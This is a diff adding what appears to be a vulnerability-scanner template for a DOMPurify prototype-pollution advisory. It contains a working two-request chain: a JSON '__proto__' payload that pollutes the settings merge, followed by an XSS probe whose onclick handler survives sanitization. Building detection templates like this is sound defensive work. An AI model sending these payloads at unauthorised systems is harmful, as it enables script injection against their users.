@@ -1,0 +1,56 @@
+id: ghsa-cj63-jhhr-wcxv
+
+info:
+  name: DOMPurify USE_PROFILES Array.prototype Pollution - Event Handler Bypass
+  author: oneday
+  severity: medium
+  description: |
+    DOMPurify before 3.3.2 rebuilds ALLOWED_ATTR as a plain Array when USE_PROFILES
+    is enabled without a built-in profile, so a polluted Array.prototype.onclick
+    (or Object.prototype.onclick) counts as an allowlisted attribute and event
+    handlers survive sanitization. The template first pollutes the prototype via
+    the target's settings merge endpoint (in-process state only, nothing is
+    persisted) and then checks that an onclick handler survives DOMPurify
+    sanitization while a <script> element is still stripped. Affected: < 3.3.2
+    (tested on 3.3.1); fixed: 3.3.2.
+  reference:
+    - https://github.com/cure53/DOMPurify/security/advisories/GHSA-cj63-jhhr-wcxv
+    - https://github.com/cure53/DOMPurify/releases/tag/3.3.2
+    - https://github.com/cure53/DOMPurify/commit/5cad4cecf2e647ac66eed25bc02a2415f00dbc8b
+  classification:
+    cve-id: CVE-2026-65913
+    cwe-id: CWE-1321
+    cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:N/VI:L/VA:N/SC:L/SI:L/SA:N
+    cvss-score: 5.1
+  metadata:
+    vendor: Cure53
+    product: DOMPurify
+    verified: true
+  tags: cve,cve2026,oneday,dompurify,prototype-pollution,xss
+
+http:
+  - raw:
+      - |
+        POST /api/settings HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"filters":{"__proto__":{"onclick":true}}}
+  - raw:
+      - |
+        GET /api/render?html=%3Cscript%3Ealert(1)%3C%2Fscript%3E%3Cimg%20src%3Dx%20onclick%3D%22alert('dp-onclick-proof')%22%3E HTTP/1.1
+        Host: {{Hostname}}
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - 'onclick="alert(''dp-onclick-proof'')"'
+      - type: word
+        part: body
+        words:
+          - '<script'
+        negative: true
